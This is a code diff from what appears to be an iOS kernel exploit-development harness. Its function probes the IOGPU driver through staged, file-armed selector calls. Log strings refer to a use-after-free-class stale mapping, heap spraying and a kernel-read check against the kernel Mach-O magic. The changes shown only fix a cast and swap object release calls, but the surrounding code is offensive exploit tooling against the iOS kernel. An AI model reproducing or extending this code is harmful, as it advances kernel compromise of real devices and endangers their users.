@@ -143,7 +143,7 @@ static void p191_guards(void) {
         if (!pMain) pMain = (mach_port_t *)dlsym(iokit, "kIOMasterPortDefault");
         svc = pGet(*pMain, pMatch(CFSTR("IOGPU"), NULL));
         L([NSString stringWithFormat:@"IOGPU service=%u", svc]);
-        void *dev = devCreate(svc);
+        void *dev = devCreate((void *)(uintptr_t)svc);
         L([NSString stringWithFormat:@"IOGPUDeviceCreate -> %p", dev]);
         if (!dev) { L(@"STOP: device create failed"); if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log; }
         conn = devConn(dev);
@@ -177,7 +177,7 @@ static void p191_guards(void) {
     if (kr1 != 0) {
         L(@"L1 failed — the 24C65 sel-0x24 ABI needs the device-object path; "
           @"the raw-call shape is recorded for v2 (resource object via IOGPUResourceCreateIOSurface)");
-        [surf release];
+        CFRelease(surf);
         if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log;
     }
 
@@ -216,7 +216,7 @@ static void p191_guards(void) {
     } else {
         p191_in = 0;
         L(@"L2 TRAP (caught) — aborting the ladder here, arm files untouched");
-        [surf release];
+        CFRelease(surf);
         if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log;
     }
     L([NSString stringWithFormat:@"sel27(bit1=1) kr=0x%x mapOut=0x%llx",
@@ -233,7 +233,7 @@ static void p191_guards(void) {
     if (![[NSFileManager defaultManager] fileExistsAtPath:arm]) {
         L(@"not armed (Documents/p191_arm.txt absent) — L3/L4 skipped, ladder ends clean");
         L(@"VERDICT: plumbing stages recorded; arm L3 to answer the stale-mapping question");
-        [surf release];
+        CFRelease(surf);
         if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log;
     }
     [[NSFileManager defaultManager] removeItemAtPath:arm error:nil];  /* consumed */
@@ -291,7 +291,7 @@ static void p191_guards(void) {
     L(@"--- VERDICT ---");
     L(@"hasKread stays NO — the gate remains kread32(kbase)==0xfeedfacf.");
     L(@"Occupancy/UAF-class receipts only. No spray this run. One risky call per arm.");
-    [surf release];
+    CFRelease(surf);
     SYNC();
     if (lfd >= 0) close(lfd);
     return log;
